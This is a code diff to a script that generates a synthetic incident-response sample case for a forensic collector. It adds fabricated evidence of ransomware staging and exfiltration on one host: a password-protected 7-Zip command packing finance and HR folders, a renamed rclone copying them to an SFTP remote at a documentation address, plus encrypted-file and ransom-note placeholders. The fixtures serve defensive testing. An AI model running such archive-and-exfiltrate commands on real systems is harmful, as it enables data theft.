@@ -290,6 +290,11 @@ def db02():
         _service("2026-05-02T09:33:00Z", host, 7045, "FakeSvc", DROPPER),
         # the source side of the WinRM pivot into DC-01
         _explicit("2026-05-02T09:49:59Z", host, ACCOUNT, ACCOUNT, "DC-01", "HTTP/DC-01", POWERSHELL),
+        # v2.9: the shared folders packed with a password, then sent out by a renamed rclone
+        _e("2026-05-02T09:53:00Z", 4688, host, "7-Zip started", process="7z.exe", parent_process="cmd.exe", user=ACCOUNT,
+           cmdline="\"C:\\Program Files\\7-Zip\\7z.exe\" a -pSAMPLE -v2g C:\\ProgramData\\sync\\f.7z D:\\Finance D:\\HR"),
+        _e("2026-05-02T10:01:30Z", 4688, host, "copy tool started", process="svcsync.exe", parent_process="cmd.exe", user=ACCOUNT,
+           cmdline=f"{RCLONE} copy C:\\ProgramData\\sync store:in --config C:\\ProgramData\\sync\\rclone.conf --transfers 8"),
     ]
     processes = [
         {"pid": 5210, "ppid": 5100, "name": "svchost.exe", "path": DROPPER,
@@ -500,12 +505,95 @@ def with_record_ids(events: list[dict], host: str) -> list[dict]:
     return out
 
 
+# v2.9: what the collector copies and scans. All synthetic: the binary files are built by
+# examples/synthetic_files.py, the note's text is invented, and every address is documentation space.
+RCLONE = "C:\\ProgramData\\sync\\svcsync.exe"
+SVC_SID = "S-1-5-21-1004336348-1177238915-682003330-1612"
+RCLONE_SHA1 = hashlib.sha1(b"afa-sample-rclone").hexdigest()
+NOTE = "HOW_TO_RESTORE_FILES.txt"
+
+
+def _src(source, location, state="read", count=1, detail="", method=""):
+    return {"source": source, "location": location, "state": state, "count": count, "denied_items": 0,
+            "method": method, "detail": detail}
+
+
+def _scan(**kw):
+    base = {"complete": True, "seconds": 41.7, "budget_seconds": 120, "roots": ["D:\\", "C:\\Users", "C:\\ProgramData"],
+            "skipped": ["C:\\Windows"], "files": 84211, "folders": 9120, "folders_left": 0, "folders_denied": 0,
+            "folders_failed": 0, "first_error": "", "archives": [], "archive_count": 0, "named": [],
+            "appended_extensions": [], "repeated_files": [{"name": "LICENSE.txt", "size": 1071, "folders": 41,
+             "first_created": "2025-11-04T08:00:00Z", "last_created": "2026-03-02T11:20:00Z",
+             "sample": "C:\\Program Files\\App\\lib\\LICENSE.txt", "sha256": "", "text": ""}], "extensions": []}
+    base.update(kw)
+    return base
+
+
+def back_half(host: str) -> tuple[dict, dict, list, list]:
+    """(json files, raw files, sources, profiles) that collector 2.9 adds for this host."""
+    from synthetic_files import build_amcache, build_shimcache, build_srum
+    prefetch = _src("prefetch", "C:\\Windows\\Prefetch", "read", 1, "EnablePrefetcher=3; SysMain service Running (Auto)")
+    scan_ok = _src("file scan", "D:\\, C:\\Users, C:\\ProgramData", "read", 84211)
+    if host == "DC-01":
+        # a source a security product refused: recorded, and never read as clean
+        return ({"file_scan.json": _scan(), "transfer_tools.json": []}, {},
+                [prefetch, scan_ok, _src("amcache", "C:\\Windows\\appcompat\\Programs\\Amcache.hve", "denied", 0, "Access to the path is denied."),
+                 _src("srum", "C:\\Windows\\System32\\sru\\SRUDB.dat", "read", 1, "", "file read")],
+                [])
+    apps = [{"path": "C:\\Program Files\\7-Zip\\7z.exe", "sha1": hashlib.sha1(b"7z").hexdigest(), "time": "2026-01-12T10:00:00Z",
+             "size": 560640, "publisher": "igor pavlov", "product": "7-zip"},
+            {"path": "C:\\Windows\\System32\\cmd.exe", "time": "2026-01-10T10:00:00Z", "size": 289792, "publisher": "microsoft corporation"}]
+    vol = "\\Device\\HarddiskVolume3"
+    quiet = [{"ts": f"2026-05-0{d}T{h:02d}:00:00Z", "app": f"{vol}\\Windows\\System32\\svchost.exe", "sid": "S-1-5-20",
+              "sent": 180000 + 900 * h, "received": 950000} for d in (1, 2) for h in range(0, 10, 3)]
+    srcs = [prefetch, scan_ok, _src("amcache", "C:\\Windows\\appcompat\\Programs\\Amcache.hve", method="file read"),
+            _src("srum", "C:\\Windows\\System32\\sru\\SRUDB.dat", method="volume read",
+                 detail="the file was locked by another process, so its clusters were read from the volume while it was in use"),
+            _src("shimcache", "HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\AppCompatCache", method="registry value")]
+    if host != "DB-02":
+        def own(rows, key):     # this host's own clock wrote these times
+            return [{**r, key: at(host, r[key])} for r in rows]
+        return ({"file_scan.json": _scan(), "transfer_tools.json": []},
+                {"Amcache.hve": build_amcache(own(apps, "time")),
+                 "SRUDB.dat": build_srum(own(quiet, "ts"), own([{"ts": q["ts"], "app": q["app"], "sid": q["sid"]} for q in quiet], "ts"), state=2)},
+                srcs, [])
+    # db-02, the ransomware back half: staged and sent from here, then encrypted
+    tool = {"path": RCLONE, "sha1": RCLONE_SHA1, "time": "2026-05-02T09:58:20Z", "size": 61865984, "publisher": "", "product": "rclone"}
+    net = quiet + [{"ts": "2026-05-02T10:10:00Z", "app": f"{vol}\\ProgramData\\sync\\svcsync.exe", "sid": SVC_SID, "sent": 2_914_000_000, "received": 9_100_000},
+                   {"ts": "2026-05-02T10:18:00Z", "app": f"{vol}\\ProgramData\\sync\\svcsync.exe", "sid": SVC_SID, "sent": 1_371_000_000, "received": 4_200_000}]
+    use = [{"ts": n["ts"], "app": n["app"], "sid": n["sid"], "read": n["sent"], "written": 4096} for n in net]
+    minutes = [{"minute": f"2026-05-02T10:{m:02d}Z", "count": c} for m, c in ((20, 212), (21, 940), (22, 1033), (23, 871), (24, 148))]
+    scan = _scan(
+        archives=[{"path": "D:\\Backup\\old\\db-2025.zip", "name": "db-2025.zip", "size": 734003200, "created": "2025-12-31T22:00:00Z", "modified": "2025-12-31T22:14:00Z"},
+                  *[{"path": f"C:\\ProgramData\\sync\\f.7z.00{i}", "name": f"f.7z.00{i}", "size": s, "created": f"2026-05-02T09:5{i}:10Z", "modified": f"2026-05-02T09:5{i}:58Z"}
+                    for i, s in ((3, 2147483648), (4, 2130706432))]], archive_count=3,
+        named=[{"path": RCLONE, "name": "svcsync.exe", "size": 61865984, "created": "2026-05-02T09:58:20Z", "modified": "2025-11-21T12:00:00Z", "sha1": "", "sha256": ""},
+               {"path": "C:\\Program Files\\7-Zip\\7z.exe", "name": "7z.exe", "size": 560640, "created": "2026-01-12T10:00:00Z", "modified": "2025-11-01T00:00:00Z",
+                "sha1": hashlib.sha1(b"7z").hexdigest().upper(), "sha256": hashlib.sha256(b"7z").hexdigest().upper()}][1:],
+        appended_extensions=[{"extension": "k7sample", "count": 3204, "bytes": 18_730_000_000, "folders": 412, "first_modified": "2026-05-02T10:20:04Z",
+                              "last_modified": "2026-05-02T10:24:31Z", "samples": ["D:\\Finance\\2026\\budget.xlsx.k7sample", "D:\\HR\\contracts.docx.k7sample"], "minutes": minutes}])
+    scan["repeated_files"].insert(0, {"name": NOTE, "size": 214, "folders": 412, "first_created": "2026-05-02T10:20:05Z", "last_created": "2026-05-02T10:24:33Z",
+                                      "sample": f"D:\\Finance\\{NOTE}", "sha256": hashlib.sha256(b"note").hexdigest().upper(),
+                                      "text": "SYNTHETIC SAMPLE NOTE. This text stands in for a ransom note in the AFA sample case. No real group wrote it."})
+    settings = [{"tool": "rclone", "kind": "config", "path": "C:\\ProgramData\\sync\\rclone.conf", "size": 164, "created": "2026-05-02T09:58:40Z",
+                 "modified": "2026-05-02T09:58:40Z", "sha256": hashlib.sha256(b"conf").hexdigest().upper(), "encrypted": False, "lines": [], "line_count": 0, "error": "",
+                 "remotes": [{"name": "store", "settings": {"type": "sftp", "host": "203.0.113.77", "user": "drop01"}, "secrets_present": ["pass"]}]}]
+    return ({"file_scan.json": scan, "transfer_tools.json": settings},
+            {"Amcache.hve": build_amcache(apps + [tool]), "SRUDB.dat": build_srum(net, use, state=2),
+             "AppCompatCache.bin": build_shimcache([(RCLONE, "2025-11-21T12:00:00Z"), ("C:\\Program Files\\7-Zip\\7z.exe", "2025-11-01T00:00:00Z")])},
+            srcs + [_src("transfer tool settings", "rclone, WinSCP and MEGAsync folders of each profile")],
+            [{"sid": SVC_SID, "path": f"C:\\Users\\{ACCOUNT}"}])
+
+
 def write_package(host: str, files: dict, dirname: str) -> None:
     pkg = OUT / dirname
     pkg.mkdir(parents=True, exist_ok=True)
     files = dict(files)
     files["events.json"] = with_record_ids(files["events.json"], host)
     files["coverage.json"] = build_coverage(host, files["events.json"], files.get("sysmon.json"))
+    more, raw, sources, profiles = back_half(host)
+    files.update(more)
+    files["coverage.json"]["sources"] = sources
     os_cap, role = HOST_ROLE[host]
     entries = []
     for name, data in files.items():
@@ -513,15 +601,26 @@ def write_package(host: str, files: dict, dirname: str) -> None:
         path.write_text(json.dumps(data, indent=2))
         sha = hashlib.sha256(path.read_bytes()).hexdigest().upper()
         entries.append({"name": name, "sha256": sha, "count": len(data) if isinstance(data, list) else 1})
+    raw_files = []
+    (pkg / "raw").mkdir(exist_ok=True)
+    for name, data in raw.items():
+        (pkg / "raw" / name).write_bytes(data)
+        sha = hashlib.sha256(data).hexdigest().upper()
+        entries.append({"name": f"raw/{name}", "sha256": sha, "count": 0, "raw": True})
+        raw_files.append({"name": f"raw/{name}", "sha256": sha, "source_sha256": sha, "size": len(data), "match": True, "error": "",
+                          "exported_at": "2026-05-02T10:30:20Z", "note": "synthetic (examples/synthetic_files.py)",
+                          "source": {"Amcache.hve": "amcache", "SRUDB.dat": "srum"}.get(name, "shimcache"), "method": "file read",
+                          "path": {"Amcache.hve": "C:\\Windows\\appcompat\\Programs\\Amcache.hve",
+                                   "SRUDB.dat": "C:\\Windows\\System32\\sru\\SRUDB.dat"}.get(name, "HKLM\\...\\AppCompatCache")})
     manifest = {
-        "case_id": "IR-2026-045", "operator": "T.Nelson", "collector_version": "2.8.0",
+        "case_id": "IR-2026-045", "operator": "T.Nelson", "collector_version": "2.9.0",
         "profile": "quick",
         "host": {"computer": host, "os": os_cap, "os_version": "10.0.20348",
                  "boot_time": at(host, "2026-05-01T22:00:00Z"), "current_user": "OPS\\ir-collector",
                  "collected_at": at(host, "2026-05-02T10:30:00Z"),
                  "time_source": CLOCK[host]["time_source"], "last_sync": CLOCK[host]["last_sync"],
                  "domain": DNS_DOMAIN, "domain_joined": True, "domain_role": role,
-                 "netbios_domain": DOMAIN, "ips": [HOST_IP[host]]},
+                 "netbios_domain": DOMAIN, "ips": [HOST_IP[host]], "profiles": profiles},
         # the reference clock's time (the collecting workstation), not the host's
         "collected_at": "2026-05-02T10:30:00Z",
         "clock": _clock(host),
@@ -532,7 +631,7 @@ def write_package(host: str, files: dict, dirname: str) -> None:
                        "parameters": {"profile": "quick", "case_id": "IR-2026-045", "days": 7,
                                       "max_events": 2000, "raw_logs": False, "throttle_limit": 16}},
         "warnings": [], "channel_counts": {},
-        "raw_logs": [],
+        "raw_logs": [], "raw_files": raw_files, "sources": sources,
         "raw_logs_staging": {"mode": "off", "target_path": "", "removed": None,
                              "note": "synthetic sample (examples/make_sample_case.py): no raw .evtx files; "
                                      "records are cited by their number in each host's own log"},
